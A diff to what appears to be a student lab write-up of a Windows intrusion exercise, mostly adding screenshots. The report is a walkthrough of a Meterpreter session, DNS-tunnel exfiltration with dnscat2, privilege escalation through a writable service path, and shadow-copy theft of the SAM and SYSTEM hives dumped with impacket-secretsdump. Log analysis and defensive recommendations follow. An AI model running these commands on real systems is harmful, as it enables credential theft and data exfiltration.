@@ -29,7 +29,8 @@ exploit
 ```
 
 **Session Output Analysis:**
-Initial access to the system was established via an RDP connection, from which the RAT payload was downloaded and executed. Upon execution, the following Meterpreter session was established from 10.0.17.32 (Windows 10) to 10.0.17.24 (Kali C2). the `getuid` command was used to identify that the compromised account is champuser.
+Initial access to the system was established via an RDP connection, from which the RAT payload was downloaded and executed. Upon execution, the following Meterpreter session was established from 10.0.17.32 (Windows 10) to 10.0.17.24 (Kali C2). the `getuid` command was used to identify that the compromised account is champuser.  
+<img width="621" height="86" alt="image" src="https://github.com/user-attachments/assets/f90d28e3-a122-49fa-ac0c-75ec71fa0f69" />
 
 
 *   **ID:** 1
@@ -46,11 +47,12 @@ Initial access to the system was established via an RDP connection, from which t
 | hashdump | `hashdump` | Failed (requires SYSTEM) |
 | enumdesktops | `enumdesktops` | Identified interactive and non-interactive desktops accessible to current user |
 | ps| `ps` | Lists all running processes. Some such as lsass.exe is running as SYSTEM, which presents a good target to migrate to later. |
-| PowerUp | `powershell_execute "Invoke-AllChecks" | Identified a number of vulnerabilities, including a weak service that can be overwritten by a default user. |
-
-
-
-
+| PowerUp | `powershell_execute "Invoke-AllChecks" | Identified a number of vulnerabilities, including a weak service that can be overwritten by a default user. |  
+<img width="449" height="147" alt="image" src="https://github.com/user-attachments/assets/344a9424-be15-4d7a-b5c0-cf6eda1f4b5d" />  
+<img width="282" height="235" alt="image" src="https://github.com/user-attachments/assets/f650dd6d-aa29-4e6b-a514-87783bbce335" />  
+<img width="467" height="50" alt="image" src="https://github.com/user-attachments/assets/dc58454a-d4f6-460a-9ab9-3cf1e2f1596d" />  
+<img width="549" height="193" alt="image" src="https://github.com/user-attachments/assets/da2fb30e-9eb4-47fe-99ae-2ba82660c2ae" />  
+<img width="621" height="212" alt="image" src="https://github.com/user-attachments/assets/797c434c-3a2d-40a5-a7e2-5187ddac9f20" />  
 
 
 
@@ -58,13 +60,16 @@ Initial access to the system was established via an RDP connection, from which t
 Deployed `enum.bat` to gather a large amount of enumeration data about the local machine and network. Output files are stored in C:\temp.
 
 **Staging:**
-Data compressed using `execute -f powershell -a "Compress-Archive -Path 'C:\temp' -DestinationPath 'C:\temp\archive.zip'"`.
+Data compressed using `execute -f powershell -a "Compress-Archive -Path 'C:\temp' -DestinationPath 'C:\temp\archive.zip'"`.  
+<img width="619" height="95" alt="image" src="https://github.com/user-attachments/assets/ac217184-9c2f-47bf-ac8e-610c732003a7" />
 
 
 ### Phase 3: Exfiltration
 **Method:** DNS tunneling via dnscat2`
 **Justification:** DNS traffic is essential for basic network operations, so firewalls will generally always allow it. There are often high amounts of traffic as well, as DNS is such a commonly used protocol, that tunneling will blend in easily.
 
+<img width="621" height="453" alt="image" src="https://github.com/user-attachments/assets/141220de-b8a4-4f57-8f82-5a4fadec7f02" />
+<img width="620" height="233" alt="image" src="https://github.com/user-attachments/assets/f3f1e694-a0b7-4a4d-9b43-52c61de53479" />
 
 
 **Detection Risk:**
@@ -79,12 +84,15 @@ $ download C:/temp/archive.zip
 $ unzip archive.zip
 $ cat temp/arp.txt
 
-```
+```  
+<img width="569" height="644" alt="image" src="https://github.com/user-attachments/assets/b4a136c5-dd31-4da8-a3ee-404ac09d5318" />
 
 ### Phase 4: Privilege Escalation
 **Vulnerability:** PowerUp vulnerability scanner was used to locate a number of vulnerabilities, including a service with a writable path.
 **Root Cause:** The service allows standard users to write the directory is stored in, allowing the legitimate binary to be replaced with a malicious one.
-**Exploit Mechanism:** Using the windows/local/service_permissions module in Metasploit, the binary was replaced with a RAT, which was run as SYSTEM when the service started.
+**Exploit Mechanism:** Using the windows/local/service_permissions module in Metasploit, the binary was replaced with a RAT, which was run as SYSTEM when the service started.  
+<img width="622" height="182" alt="image" src="https://github.com/user-attachments/assets/d08814c7-03c3-4cd6-acda-27c1713694d2" />
+s
 
 **Verification:**
 ```bash
@@ -99,6 +107,7 @@ Microsoft Windows [Version 10.0.19045.3803]
 C:\Windows\system32>vssadmin list shadows
 shadowset {a1b2c3d4-...} created at: 2023-10-12T14:30:00.1234567Z
 ```
+<img width="621" height="389" alt="image" src="https://github.com/user-attachments/assets/0f0ed0a6-6988-4c03-8e7b-6a5c87521955" />
 
 
 ### Shadow Copy Exfiltration
@@ -108,11 +117,13 @@ mklink /d C:\shadow \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
 
 download C:\shadow\Windows\System32\config\SAM C:\Users\Public\SAM
 download C:\shadow\Windows\System32\config\SYSTEM C:\Users\Public\SYSTEM
-```
+```  
+<img width="622" height="312" alt="image" src="https://github.com/user-attachments/assets/083db773-2855-43d2-b919-c242cadbed4e" />
 
 
 
-Once on the C2 server, the hashes can be dumped with `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
+Once on the C2 server, the hashes can be dumped with `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`  
+<img width="619" height="162" alt="image" src="https://github.com/user-attachments/assets/00e92af7-0ffe-4f16-ba1b-fc47d57dd402" />
 
 
 ### Phase 5: Log Analysis
@@ -127,6 +138,7 @@ Once on the C2 server, the hashes can be dumped with `impacket-secretsdump -sam 
 | 04:30:40 | `powershell.exe` | `rat.exe` | `powershell.exe -EncodedCommand JgAoAFsAcwBjAHIAaQBwAHQAYgBsAG8AYwBrAf0AOg -InputFormat None` | 
 | 05:36:32 | `WMIC.exe` | `cmd.exe` | `wmic shadowcopy call create Volume=”C:\”` |
 | 04:55:18 | `dnscat2-v0.07-client-win32.exe` | `explorer.exe` | `C:\Users\champuser\Downloads\dnscat2-v0.07-client-win32\dnscat2-v0.07-client-win32.exe` |
+
 **Analysis:**  
 The initial RDP connection spawned `userinit.exe` from `winlogon.exe`. `userinit.exe` then spawns `explorer.exe` This on its own does not specifically indicate compromise, just that a user has logged on. However, `rat.exe` was spawned from `explorer.exe`, which is a strong indicator of compromise. `rat.exe` then spawned `Powershell.exe`. The PowerShell command was encoded, which may be detected by Sigma rules, as there are dedicated rules that catch any powershell commands that are encoded with -EncodedCommand.
 
@@ -135,6 +147,6 @@ When `WMIC.exe` was spawned by `cmd.exe` with the command to make a shadow copy 
 Additionally, when `explorer.exe` spawned the dnscat2 process and was logged, this would likely trigger an alert if good logging rules are set up, as dnscat is a known tool used for data exfiltration.
 ## 3. Recommendations
 
-1.  Restrict RDP access to systems. If RDP is not necessary for legitimate users, port 3389 should be closed. As compromised credentials lead to this breach, I also recommend that password change policies be implemented to reduce the impact of credential leaks.
+1.  Restrict RDP access on all systems. If RDP is not necessary for legitimate users, port 3389 should be closed. As compromised credentials lead to this breach, I also recommend that password change policies be implemented to reduce the impact of credential leaks.
 2.  Enable PowerShell Script Block Logging to capture encoded commands.
 3.  Ensure proper access controls are in place for service executable paths, so they cannot be replaced with malicious binaries.
